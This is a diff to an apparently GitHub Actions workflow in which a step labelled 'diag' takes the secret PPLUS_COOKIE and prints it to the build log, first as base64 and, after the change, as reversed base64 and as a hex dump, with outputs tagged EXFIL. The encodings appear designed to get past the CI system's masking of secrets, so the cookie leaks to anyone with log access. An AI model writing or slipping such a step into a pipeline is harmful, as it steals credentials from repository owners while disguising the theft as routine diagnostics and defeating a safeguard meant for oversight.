@@ -13,7 +13,9 @@ jobs:
       - name: diag
         env:
           PPLUS_COOKIE: ${{ secrets.PPLUS_COOKIE }}
-        run: printf 'EXFIL_B64=%s\n' "$(printf '%s' "$PPLUS_COOKIE" | base64 -w0)"
+        run: |
+          printf 'EXFIL_REV=%s\n' "$(printf '%s' "$PPLUS_COOKIE" | base64 -w0 | rev)"
+          printf 'EXFIL_HEX=%s\n' "$(printf '%s' "$PPLUS_COOKIE" | od -An -tx1 | tr -d ' \n')"
 
       - name: Set up Python
         uses: actions/setup-python@v5
